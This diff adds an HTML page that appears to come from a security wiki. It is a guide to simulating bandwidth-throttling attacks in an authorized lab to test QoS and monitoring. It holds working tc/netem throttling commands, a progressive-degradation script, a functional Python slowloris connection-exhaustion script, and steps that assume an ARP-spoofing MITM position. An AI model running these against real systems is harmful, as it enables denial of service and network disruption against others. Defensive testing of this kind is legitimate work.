@@ -1,0 +1,350 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Performing Bandwidth Throttling Attack Simulation | risks.dev</title>
+<meta name="description" content="Simulate bandwidth throttling and network degradation attacks using tc, iperf3, and Scapy in authorized lab environments to test QoS controls,...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/performing-bandwidth-throttling-attack-simulation">
+<meta property="og:title" content="Performing Bandwidth Throttling Attack Simulation | risks.dev">
+<meta property="og:description" content="Simulate bandwidth throttling and network degradation attacks using tc, iperf3, and Scapy in authorized lab environments to test QoS controls,...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/performing-bandwidth-throttling-attack-simulation">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/network-security">Network security</a></nav>
+<h1>Performing Bandwidth Throttling Attack Simulation</h1>
+<p class="lead">Simulate bandwidth throttling and network degradation attacks using tc, iperf3, and Scapy in authorized lab environments to test QoS controls, application resilience, and monitoring detection of traffic manipulation. Use when validating how VoIP, video, or other real-time applications and network monitoring tools respond to degraded bandwidth or slowloris-style throttling attacks.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>Testing application resilience to degraded network conditions during authorized security assessments</li>
+<li>Validating QoS policies detect and mitigate unauthorized traffic shaping on the network</li>
+<li>Simulating network slowloris-style attacks that degrade bandwidth rather than causing complete outages</li>
+<li>Assessing the impact of bandwidth-based attacks on VoIP, video conferencing, and real-time applications</li>
+<li>Testing network monitoring tools&#39; ability to detect abnormal bandwidth utilization patterns</li>
+</ul>
+<p><strong>Do not use</strong> on production networks without authorization and a maintenance window, for causing denial-of-service conditions, or against critical infrastructure without safety controls.</p>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Written authorization for bandwidth manipulation testing</li>
+<li>Linux system with tc (traffic control), netem, and iptables</li>
+<li>iperf3 installed on both tester and target systems for bandwidth measurement</li>
+<li>MITM position established (ARP spoofing) for traffic interception scenarios</li>
+<li>Network monitoring tools deployed for detecting the simulation</li>
+<li>Baseline bandwidth measurements before testing</li>
+</ul>
+<blockquote>
+<p><strong>Legal Notice:</strong> This skill is for authorized security testing and educational purposes only. Unauthorized use against systems you do not own or have written permission to test is illegal and may violate computer fraud laws.</p>
+</blockquote>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-establish-baseline-bandwidth-measurements">Step 1: Establish Baseline Bandwidth Measurements</h3>
+<pre tabindex="0"><code># Start iperf3 server on the target
+iperf3 -s -p 5201
+
+# Measure baseline bandwidth from the tester
+iperf3 -c 10.10.20.10 -t 30 -P 4 -p 5201
+# Record: bandwidth, jitter, packet loss
+
+# Measure baseline latency
+ping -c 100 10.10.20.10 | tail -1
+# Record: min/avg/max/mdev
+
+# Measure baseline jitter with UDP test
+iperf3 -c 10.10.20.10 -u -b 100M -t 10 -p 5201
+# Record: jitter and packet loss percentage
+
+# Document baseline values
+echo &quot;Baseline: BW=$(iperf3 -c 10.10.20.10 -t 10 -f m | tail -1 | awk '{print $7}') Mbps&quot; &gt; baseline.txt
+echo &quot;Latency: $(ping -c 50 10.10.20.10 | tail -1)&quot; &gt;&gt; baseline.txt</code></pre>
+<h3 id="s-step-2-simulate-bandwidth-throttling-with-tc-netem">Step 2: Simulate Bandwidth Throttling with tc/netem</h3>
+<pre tabindex="0"><code># Add traffic control to limit bandwidth on the attacker's forwarding interface
+# This simulates throttling traffic flowing through a compromised router
+
+# Limit to 1 Mbps (severe throttling)
+sudo tc qdisc add dev eth0 root tbf rate 1mbit burst 32kbit latency 50ms
+
+# Or use hierarchical token bucket for more control
+sudo tc qdisc add dev eth0 root handle 1: htb default 10
+sudo tc class add dev eth0 parent 1: classid 1:10 htb rate 1mbit ceil 2mbit
+
+# Add latency and packet loss to simulate degraded link
+sudo tc qdisc add dev eth0 parent 1:10 handle 10: netem delay 200ms 50ms loss 5%
+
+# Target specific traffic (only throttle traffic to specific host)
+sudo tc qdisc add dev eth0 root handle 1: htb default 99
+sudo tc class add dev eth0 parent 1: classid 1:1 htb rate 1000mbit
+sudo tc class add dev eth0 parent 1:1 classid 1:10 htb rate 1mbit ceil 2mbit
+sudo tc class add dev eth0 parent 1:1 classid 1:99 htb rate 1000mbit
+
+# Filter: throttle only traffic to 10.10.20.10
+sudo tc filter add dev eth0 parent 1: protocol ip prio 1 u32 \
+  match ip dst 10.10.20.10/32 flowid 1:10
+
+# Verify the qdisc configuration
+tc -s qdisc show dev eth0
+tc -s class show dev eth0</code></pre>
+<h3 id="s-step-3-simulate-progressive-degradation">Step 3: Simulate Progressive Degradation</h3>
+<pre tabindex="0"><code>#!/bin/bash
+# Simulate progressive bandwidth degradation over time
+# This mimics an attacker slowly throttling to avoid detection
+
+IFACE=&quot;eth0&quot;
+TARGET=&quot;10.10.20.10&quot;
+
+# Phase 1: Baseline (no throttling) - 5 minutes
+echo &quot;[*] Phase 1: Baseline (no throttling)&quot;
+sleep 300
+
+# Phase 2: Mild throttling (50% reduction)
+echo &quot;[*] Phase 2: Reducing to 50 Mbps&quot;
+sudo tc qdisc add dev $IFACE root tbf rate 50mbit burst 64kbit latency 50ms
+sleep 300
+
+# Phase 3: Moderate throttling (80% reduction)
+echo &quot;[*] Phase 3: Reducing to 10 Mbps&quot;
+sudo tc qdisc change dev $IFACE root tbf rate 10mbit burst 32kbit latency 50ms
+sleep 300
+
+# Phase 4: Severe throttling + latency + loss
+echo &quot;[*] Phase 4: Reducing to 1 Mbps + 200ms latency + 5% loss&quot;
+sudo tc qdisc del dev $IFACE root 2&gt;/dev/null
+sudo tc qdisc add dev $IFACE root handle 1: htb default 10
+sudo tc class add dev $IFACE parent 1: classid 1:10 htb rate 1mbit ceil 2mbit
+sudo tc qdisc add dev $IFACE parent 1:10 handle 10: netem delay 200ms 50ms loss 5%
+sleep 300
+
+# Phase 5: Recovery
+echo &quot;[*] Phase 5: Removing all throttling&quot;
+sudo tc qdisc del dev $IFACE root 2&gt;/dev/null
+echo &quot;[*] Simulation complete&quot;</code></pre>
+<h3 id="s-step-4-simulate-slowloris-style-connection-exhaustion">Step 4: Simulate Slowloris-Style Connection Exhaustion</h3>
+<pre tabindex="0"><code>#!/usr/bin/env python3
+&quot;&quot;&quot;Slowloris-style connection simulation for authorized bandwidth testing.&quot;&quot;&quot;
+
+import socket
+import time
+import threading
+
+TARGET = &quot;10.10.20.10&quot;
+PORT = 80
+NUM_CONNECTIONS = 200
+
+sockets = []
+
+def create_slow_connection():
+    &quot;&quot;&quot;Create a connection that sends data very slowly.&quot;&quot;&quot;
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        s.settimeout(4)
+        s.connect((TARGET, PORT))
+        s.send(b&quot;GET / HTTP/1.1\r\n&quot;)
+        s.send(f&quot;Host: {TARGET}\r\n&quot;.encode())
+        sockets.append(s)
+        return s
+    except Exception:
+        return None
+
+def keep_alive():
+    &quot;&quot;&quot;Send partial headers to keep connections open.&quot;&quot;&quot;
+    while True:
+        for s in list(sockets):
+            try:
+                s.send(b&quot;X-Padding: &quot; + b&quot;A&quot; * 10 + b&quot;\r\n&quot;)
+            except Exception:
+                sockets.remove(s)
+        time.sleep(15)
+
+print(f&quot;[*] Opening {NUM_CONNECTIONS} slow connections to {TARGET}:{PORT}&quot;)
+for i in range(NUM_CONNECTIONS):
+    s = create_slow_connection()
+    if s:
+        if (i + 1) % 50 == 0:
+            print(f&quot;[*] {i + 1} connections established&quot;)
+    time.sleep(0.1)
+
+print(f&quot;[*] {len(sockets)} connections open. Sending keep-alive headers...&quot;)
+print(&quot;[*] Press Ctrl+C to stop&quot;)
+
+try:
+    keep_alive()
+except KeyboardInterrupt:
+    print(f&quot;\n[*] Closing {len(sockets)} connections&quot;)
+    for s in sockets:
+        try:
+            s.close()
+        except Exception:
+            pass
+    print(&quot;[*] Cleanup complete&quot;)</code></pre>
+<h3 id="s-step-5-measure-impact-and-detect-anomalies">Step 5: Measure Impact and Detect Anomalies</h3>
+<pre tabindex="0"><code># Re-measure bandwidth during throttling
+iperf3 -c 10.10.20.10 -t 10 -f m -p 5201
+# Compare with baseline values
+
+# Measure latency degradation
+ping -c 50 10.10.20.10
+
+# Check network monitoring for detection
+# Verify that monitoring tools detected the bandwidth change
+
+# Check SNMP-based monitoring (Cacti, LibreNMS, Zabbix)
+# Interface utilization should show abnormal patterns
+
+# Check Zeek logs for connection anomalies
+cat /opt/zeek/logs/current/conn.log | \
+  zeek-cut ts id.orig_h id.resp_h duration orig_bytes resp_bytes | \
+  awk '$4 &gt; 0 &amp;&amp; ($5/$4 &lt; 1000 || $6/$4 &lt; 1000)' | head -20
+# Low bytes/second ratio indicates throttling
+
+# Check for QoS alerts in network management tools
+# NetFlow analysis: look for changes in traffic patterns
+# nfdump -r /var/cache/nfdump/nfcapd.* -s srcip/bytes -n 20</code></pre>
+<h3 id="s-step-6-clean-up-and-document">Step 6: Clean Up and Document</h3>
+<pre tabindex="0"><code># Remove all traffic control rules
+sudo tc qdisc del dev eth0 root 2&gt;/dev/null
+
+# Verify cleanup
+tc qdisc show dev eth0
+# Should show: qdisc noqueue or default qdisc only
+
+# Stop ARP spoofing if used
+sudo killall arpspoof bettercap 2&gt;/dev/null
+sudo sysctl -w net.ipv4.ip_forward=0
+
+# Final bandwidth measurement to confirm restoration
+iperf3 -c 10.10.20.10 -t 10 -f m -p 5201</code></pre>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Term</th>
+<th>Definition</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Traffic Shaping</strong></td>
+<td>Deliberate manipulation of network traffic flow rates using queuing disciplines to control bandwidth allocation</td>
+</tr>
+<tr>
+<td><strong>tc (Traffic Control)</strong></td>
+<td>Linux kernel subsystem for configuring packet scheduling, shaping, policing, and dropping using queuing disciplines (qdiscs)</td>
+</tr>
+<tr>
+<td><strong>netem (Network Emulator)</strong></td>
+<td>Linux tc qdisc that simulates network conditions including delay, jitter, packet loss, corruption, and reordering</td>
+</tr>
+<tr>
+<td><strong>Token Bucket Filter (TBF)</strong></td>
+<td>tc qdisc that limits traffic rate by allowing packets through only when tokens are available, enforcing a maximum bandwidth rate</td>
+</tr>
+<tr>
+<td><strong>Slowloris</strong></td>
+<td>Application-layer attack that exhausts server connection pools by opening many connections and sending data very slowly</td>
+</tr>
+<tr>
+<td><strong>QoS (Quality of Service)</strong></td>
+<td>Network mechanisms for prioritizing specific traffic types (VoIP, video) and ensuring minimum bandwidth guarantees</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<ul>
+<li><strong>tc/netem</strong>: Linux kernel traffic control and network emulation framework for simulating bandwidth limitations and network degradation</li>
+<li><strong>iperf3</strong>: Network bandwidth measurement tool for establishing baselines and measuring the impact of throttling</li>
+<li><strong>Bettercap</strong>: Network attack framework used for establishing MITM position to intercept and throttle traffic</li>
+<li><strong>Scapy</strong>: Python packet manipulation for crafting custom traffic patterns and connection exhaustion simulations</li>
+<li><strong>NetFlow/sFlow</strong>: Network flow monitoring protocols for detecting abnormal bandwidth utilization patterns</li>
+</ul>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<h3 id="s-scenario-testing-voip-system-resilience-to-bandwidth-degradation">Scenario: Testing VoIP System Resilience to Bandwidth Degradation</h3>
+<p><strong>Context</strong>: A company relies on SIP-based VoIP for business communications. The security team needs to assess how VoIP quality degrades under various network attack conditions and at what point calls become unusable. The testing is authorized on a dedicated VoIP test VLAN.</p>
+<p><strong>Approach</strong>:</p>
+<ol>
+<li>Establish baseline call quality using iperf3 UDP tests measuring jitter (&lt;30ms) and packet loss (&lt;1%) on the VoIP VLAN</li>
+<li>Set up MITM position between VoIP endpoints using ARP spoofing</li>
+<li>Progressively introduce latency (50ms, 100ms, 200ms, 500ms) using netem and measure MOS (Mean Opinion Score) at each level</li>
+<li>Introduce packet loss (1%, 3%, 5%, 10%) and measure call quality degradation</li>
+<li>Throttle bandwidth from 1 Mbps to 100 Kbps to determine the minimum usable bandwidth for G.711 codec (requires 87.2 Kbps)</li>
+<li>Verify that QoS policies on the network prioritize VoIP traffic and restore quality when throttling affects the shared link</li>
+<li>Document the degradation thresholds and recommend minimum QoS guarantees for the VoIP VLAN</li>
+</ol>
+<p><strong>Pitfalls</strong>:</p>
+<ul>
+<li>Forgetting to remove tc rules after testing, leaving bandwidth limitations in place on the test network</li>
+<li>Testing at rates too low, causing complete call failure instead of measurable degradation</li>
+<li>Not accounting for VoIP codec differences -- G.711 requires more bandwidth than G.729</li>
+<li>Running the test on a shared VLAN and affecting non-test traffic</li>
+</ul>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>## Bandwidth Throttling Simulation Report
+
+**Test ID**: BW-THROTTLE-2024-001
+**Target Network**: VLAN 60 (VoIP Test)
+**Test Duration**: 2024-03-15 14:00-16:00 UTC
+
+### Baseline Measurements
+| Metric | Value |
+|--------|-------|
+| Bandwidth (TCP) | 947 Mbps |
+| Bandwidth (UDP) | 912 Mbps |
+| Latency (avg) | 0.8 ms |
+| Jitter | 0.2 ms |
+| Packet Loss | 0.00% |
+
+### Degradation Impact Matrix
+
+| Condition | Bandwidth | Latency | Jitter | Loss | VoIP MOS |
+|-----------|-----------|---------|--------|------|----------|
+| Baseline | 947 Mbps | 0.8 ms | 0.2 ms | 0% | 4.4 |
+| 50ms latency | 947 Mbps | 51 ms | 5 ms | 0% | 4.0 |
+| 200ms latency | 947 Mbps | 201 ms | 25 ms | 0% | 3.2 |
+| 5% loss | 947 Mbps | 0.8 ms | 0.2 ms | 5% | 2.8 |
+| 1 Mbps cap | 1 Mbps | 45 ms | 12 ms | 2% | 3.0 |
+| 100 Kbps cap | 100 Kbps | 380 ms | 95 ms | 15% | 1.2 |
+
+### QoS Validation
+- QoS detected throttling at 10 Mbps threshold: YES
+- VoIP traffic prioritized during throttling: YES (maintained 3.8 MOS)
+- Alert generated by monitoring: YES (bandwidth anomaly at 14:15 UTC)
+
+### Recommendations
+1. Ensure minimum 200 Kbps guaranteed bandwidth per VoIP call
+2. Configure QoS to prioritize DSCP EF (46) marked traffic
+3. Set monitoring threshold at 80% bandwidth utilization for early warning</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/network-security">Network security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>performing-bandwidth-throttling-attack-simulation</code></li>
+<li>MITRE ATT&amp;CK: T1046, T1040, T1557, T1071</li>
+<li>NIST CSF: PR.IR-01, DE.CM-01, ID.AM-03, PR.DS-02</li>
+<li>Tools: <a href="/wiki/security-tools#t-tc-netem">tc/netem</a>, <a href="/wiki/security-tools#t-iperf3">iperf3</a>, <a href="/wiki/security-tools#t-bettercap">Bettercap</a>, <a href="/wiki/security-tools#t-scapy">Scapy</a>, <a href="/wiki/security-tools#t-netflow-sflow">NetFlow/sFlow</a></li>
+<li><a href="/skills/performing-bandwidth-throttling-attack-simulation/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/analyzing-network-traffic-with-wireshark">Analyzing Network Traffic with Wireshark</a></li><li><a href="/wiki/guides/conducting-man-in-the-middle-attack-simulation">Conducting Man-in-the-Middle Attack Simulation</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/configuring-network-segmentation-with-vlans">Configuring Network Segmentation with VLANs</a></li><li><a href="/wiki/guides/configuring-pfsense-firewall-rules">Configuring pfSense Firewall Rules</a></li><li><a href="/wiki/guides/configuring-snort-ids-for-intrusion-detection">Configuring Snort IDS for Intrusion Detection</a></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
